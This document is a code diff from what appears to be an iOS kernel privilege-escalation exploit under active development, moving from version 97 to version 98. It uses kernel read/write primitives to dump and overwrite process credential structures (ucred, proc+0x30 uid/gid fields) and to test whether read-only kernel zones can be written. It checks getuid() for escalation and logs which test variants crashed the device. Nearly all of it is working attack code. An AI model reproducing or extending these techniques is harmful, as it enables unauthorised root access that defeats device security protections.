@@ -1646,89 +1646,124 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v97: B1b — (1) dump cr_rw (ucred's RW companion in writable zone),
-    //            (2) zero proc+0x30 (p_ruid/p_rgid, 16-aligned) + getuid() check.
+    // v98: B1b — Three-part test:
+    //   Part 1: F2-B geometry on scratch (safe, non-zero patterns at +0x00 and +0x08)
+    //   Part 2: ucred/proc/proc_ro alignment (read-only)
+    //   Part 3: ucred writability — write-back same value at ucred+0x40 (RISKY — LAST)
     BOOL heapWriteOK = YES; // proven in v78/v88/v94/v95
     if (p && [self chainLooksLikeKernelPointer:myUcred] && krw_is_f2b_available()) {
-        // --- PART 1: Dump cr_rw (ucred's read-write companion) ---
-        // XNU source: ucred+0x00 in kernel build is cr_rw pointer, not cr_link.
-        // ucred itself is ZONE_RO (3 death writes confirmed). cr_rw is in a
-        // writable zone — if it contains anything exploitable, that's the path.
-        uint64_t crRwPtr = 0;
-        krw_kreadbuf(myUcred, &crRwPtr, sizeof(crRwPtr));
-        [self writeRunLog:[NSString stringWithFormat:
-            @"CRRW_SYNC ucred=%#llx cr_rw=%#llx", myUcred, crRwPtr]];
 
-        if ([self chainLooksLikeKernelPointer:crRwPtr]) {
-            uint8_t crRwBuf[0x80];
-            memset(crRwBuf, 0xCC, sizeof(crRwBuf));
-            krw_kreadbuf(crRwPtr, crRwBuf, sizeof(crRwBuf));
-            for (int off = 0; off < 0x80; off += 8) {
-                uint64_t val;
-                memcpy(&val, crRwBuf + off, 8);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"CRRW_SYNC cr_rw+%#x = %#llx%@",
-                    off, val, (off % 16 == 0) ? @" [16-ALIGNED]" : @""]];
-            }
-        } else {
+        // ===== PART 1: F2-B Geometry on scratch =====
+        // v95/v97: 8 exact bytes at 16-aligned. v96: high32 zeroed at 8-mod-16.
+        // But v96 used zero (not a pattern) — neither width nor value verified.
+        // Here: write unique NON-ZERO patterns, read back 0x40 bytes after each.
+        [self writeRunLog:@"GEO_SYNC PART1 — F2-B geometry on scratch"];
+
+        uint8_t geoBase[0x40], geoAfter[0x40];
+        memset(geoBase, 0xCC, sizeof(geoBase));
+        krw_kreadbuf(scratch, geoBase, sizeof(geoBase));
+        for (int off = 0; off < 0x40; off += 8) {
+            uint64_t val;
+            memcpy(&val, geoBase + off, 8);
             [self writeRunLog:[NSString stringWithFormat:
-                @"CRRW_SYNC SKIP cr_rw=%#llx not a kernel pointer", crRwPtr]];
+                @"GEO_SYNC BASE+%#x = %#018llx%@",
+                off, val, (off % 16 == 0) ? @" [16-ALIGNED]" : @""]];
         }
 
-        // --- PART 2: Zero proc+0x30 (p_ruid/p_rgid) and check getuid() ---
-        // XNU source confirms: p_ruid(low32) | p_rgid(high32) at proc+0x30.
-        // 16-aligned, writable zone (proc+0x560 proved 3x).
-        // Kernel SHOULD read creds via ucred (proc_ro chain), not proc.
-        // If any code path reads proc p_ruid directly, getuid() might change.
-        [self writeRunLog:@"PROC30_SYNC BEGIN — cr_rw dump on disk"];
+        // Write 1: pattern to scratch+0x00 (16-aligned)
+        uint64_t pattern1 = 0xCAFEBABE12345678ULL;
+        [self writeRunLog:[NSString stringWithFormat:
+            @"GEO_SYNC WRITE1 addr=%#llx (scratch+0, 16-aligned) val=%#018llx",
+            scratch, pattern1]];
+        int gs1 = krw_kwrite64_f2b(scratch, pattern1);
+        [self writeRunLog:[NSString stringWithFormat:@"GEO_SYNC WRITE1 status=%d", gs1]];
 
-        uint64_t base30 = 0xDEAD;
-        krw_kreadbuf(p + 0x30, &base30, sizeof(base30));
-        [self writeRunLog:[NSString stringWithFormat:
-            @"PROC30_SYNC BASE val=%#llx (p_ruid=%u p_rgid=%u)",
-            base30, (uint32_t)(base30 & 0xFFFFFFFF), (uint32_t)(base30 >> 32)]];
+        memset(geoAfter, 0xCC, sizeof(geoAfter));
+        krw_kreadbuf(scratch, geoAfter, sizeof(geoAfter));
+        for (int off = 0; off < 0x40; off += 8) {
+            uint64_t valB, valA;
+            memcpy(&valB, geoBase + off, 8);
+            memcpy(&valA, geoAfter + off, 8);
+            NSString *tag = (valB != valA) ? @" ***CHANGED***" : @"";
+            [self writeRunLog:[NSString stringWithFormat:
+                @"GEO_SYNC AFTER1+%#x = %#018llx (was %#018llx)%@%@",
+                off, valA, valB, (off % 16 == 0) ? @" [16-ALIGNED]" : @"", tag]];
+        }
+        memcpy(geoBase, geoAfter, sizeof(geoBase));
 
-        uint32_t preUID = (uint32_t)getuid();
-        uint32_t preEUID = (uint32_t)geteuid();
-        uint32_t preGID = (uint32_t)getgid();
-        uint32_t preEGID = (uint32_t)getegid();
+        // Write 2: pattern to scratch+0x08 (8 mod 16)
+        uint64_t pattern2 = 0xFACEFEED87654321ULL;
         [self writeRunLog:[NSString stringWithFormat:
-            @"PROC30_SYNC PRE uid=%u euid=%u gid=%u egid=%u",
-            preUID, preEUID, preGID, preEGID]];
+            @"GEO_SYNC WRITE2 addr=%#llx (scratch+8, 8-mod-16) val=%#018llx",
+            scratch + 0x08, pattern2]];
+        int gs2 = krw_kwrite64_f2b(scratch + 0x08, pattern2);
+        [self writeRunLog:[NSString stringWithFormat:@"GEO_SYNC WRITE2 status=%d", gs2]];
 
-        // F2-B zero: write 0 to proc+0x30 (16-aligned)
-        [self writeRunLog:[NSString stringWithFormat:
-            @"PROC30_SYNC FIRE addr=%#llx (16-aligned)", p + 0x30]];
-        int zStatus = krw_kwrite64_f2b(p + 0x30, 0);
-        [self writeRunLog:[NSString stringWithFormat:
-            @"PROC30_SYNC WRITE status=%d", zStatus]];
+        memset(geoAfter, 0xCC, sizeof(geoAfter));
+        krw_kreadbuf(scratch, geoAfter, sizeof(geoAfter));
+        for (int off = 0; off < 0x40; off += 8) {
+            uint64_t valB, valA;
+            memcpy(&valB, geoBase + off, 8);
+            memcpy(&valA, geoAfter + off, 8);
+            NSString *tag = (valB != valA) ? @" ***CHANGED***" : @"";
+            [self writeRunLog:[NSString stringWithFormat:
+                @"GEO_SYNC AFTER2+%#x = %#018llx (was %#018llx)%@%@",
+                off, valA, valB, (off % 16 == 0) ? @" [16-ALIGNED]" : @"", tag]];
+        }
 
-        // Readback — landed=1 unreliable (v94), only readback proves it
-        uint64_t after30 = 0xDEAD;
-        krw_kreadbuf(p + 0x30, &after30, sizeof(after30));
-        BOOL landed = (zStatus == 0 && after30 == 0 && base30 != 0);
+        // ===== PART 2: Alignment check (read-only) =====
         [self writeRunLog:[NSString stringWithFormat:
-            @"PROC30_SYNC READBACK val=%#llx (was %#llx) landed=%d",
-            after30, base30, landed ? 1 : 0]];
+            @"ALIGN_SYNC ucred=%#llx mod16=%llu proc=%#llx mod16=%llu proc_ro=%#llx mod16=%llu",
+            myUcred, myUcred & 0xFULL, p, p & 0xFULL, myProcRo, myProcRo & 0xFULL]];
 
-        // Check getuid/geteuid/getgid/getegid AFTER the write
-        uint32_t postUID = (uint32_t)getuid();
-        uint32_t postEUID = (uint32_t)geteuid();
-        uint32_t postGID = (uint32_t)getgid();
-        uint32_t postEGID = (uint32_t)getegid();
-        BOOL uidChanged = (postUID != preUID || postEUID != preEUID);
-        [self writeRunLog:[NSString stringWithFormat:
-            @"PROC30_SYNC POST uid=%u euid=%u gid=%u egid=%u changed=%d",
-            postUID, postEUID, postGID, postEGID, uidChanged ? 1 : 0]];
+        // ===== PART 3: ucred writability — write-back same value (RISKY — LAST) =====
+        // Three deaths (v92/v93/v94) all wrote ZERO into critical ucred fields
+        // (cr_ngroups, cr_svuid). The kill might be the CONTENT, not page protection.
+        // Test: read ucred+0x40 (cr_groups[6..7], expected 0 since ngroups=4),
+        // then F2-B write the SAME value back. Survive = writable. Die = ZONE_RO.
+        [self writeRunLog:@"UCWR_SYNC PART3 — ucred writability test (parts 1-2 on disk)"];
 
+        // Dump ucred for context
+        uint8_t ucredBuf[0x80];
+        memset(ucredBuf, 0xCC, sizeof(ucredBuf));
+        krw_kreadbuf(myUcred, ucredBuf, sizeof(ucredBuf));
+        for (int off = 0; off < 0x80; off += 8) {
+            uint64_t val;
+            memcpy(&val, ucredBuf + off, 8);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"UCWR_SYNC ucred+%#x = %#llx%@",
+                off, val, (off % 16 == 0) ? @" [16-ALIGNED]" : @""]];
+        }
+
+        uint64_t ucredTarget = myUcred + 0x40;
+        uint64_t ucredVal40 = 0xDEAD;
+        krw_kreadbuf(ucredTarget, &ucredVal40, sizeof(ucredVal40));
         [self writeRunLog:[NSString stringWithFormat:
-            @"PROC30_SYNC DONE landed=%d uidChanged=%d",
-            landed ? 1 : 0, uidChanged ? 1 : 0]];
+            @"UCWR_SYNC TARGET ucred+0x40=%#llx val=%#llx", ucredTarget, ucredVal40]];
+
+        // Write back the SAME value via F2-B
+        [self writeRunLog:[NSString stringWithFormat:
+            @"UCWR_SYNC FIRE writing %#llx back to %#llx", ucredVal40, ucredTarget]];
+        int uwStatus = krw_kwrite64_f2b(ucredTarget, ucredVal40);
+        [self writeRunLog:[NSString stringWithFormat:
+            @"UCWR_SYNC WRITE status=%d", uwStatus]];
+
+        // If we reach here, the page is writable
+        uint64_t ucredAfter40 = 0xDEAD;
+        krw_kreadbuf(ucredTarget, &ucredAfter40, sizeof(ucredAfter40));
+        [self writeRunLog:[NSString stringWithFormat:
+            @"UCWR_SYNC READBACK val=%#llx (wrote %#llx) survived=1",
+            ucredAfter40, ucredVal40]];
+
+        uint32_t checkUID = (uint32_t)getuid();
+        [self writeRunLog:[NSString stringWithFormat:
+            @"UCWR_SYNC CHECK uid=%u (expect 501)", checkUID]];
+        [self writeRunLog:@"UCWR_SYNC DONE — ucred page IS writable"];
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v97: cr_rw dump + proc+0x30 zero (p_ruid/p_rgid) proc=%#llx ucred=%#llx",
+        @"B1b v98: geometry + align + ucred writability proc=%#llx ucred=%#llx",
         p, myUcred]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
@@ -1765,13 +1800,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     BOOL socketActive = krw_is_socket_carrier_active();
     BOOL f2bReady = krw_is_f2b_available();
     [self writeRunLog:[NSString stringWithFormat:
-        @"B3_SYNC SKIP v97 (no escalation write — proc+0x30 test is in B1b)"]];
-    [self append:@"B3 SKIP (v97: escalation test moved to B1b proc+0x30)"];
+        @"B3_SYNC SKIP v98 (geometry + ucred writability test in B1b)"]];
+    [self append:@"B3 SKIP (v98: geometry + ucred writability in B1b)"];
 
     // v97: B3b SKIPPED — proc_ro is ZONE_RO (confirmed: v96 B3b killed device,
     // plus XNU source shows proc_ro is in a read-only zone like ucred).
-    [self writeRunLog:@"B3b_SYNC SKIP v97 — proc_ro is ZONE_RO (v96 death + XNU source)"];
-    [self append:@"B3b SKIP (v97: proc_ro ZONE_RO confirmed by v96 death)"];
+    [self writeRunLog:@"B3b_SYNC SKIP v98 — proc_ro is ZONE_RO (v96 death + XNU source)"];
+    [self append:@"B3b SKIP (v98: proc_ro ZONE_RO confirmed by v96 death)"];
 
     [self append:[NSString stringWithFormat:
         @"=== PHASE B COMPLETE === escalated=%d", escalated ? 1 : 0]];
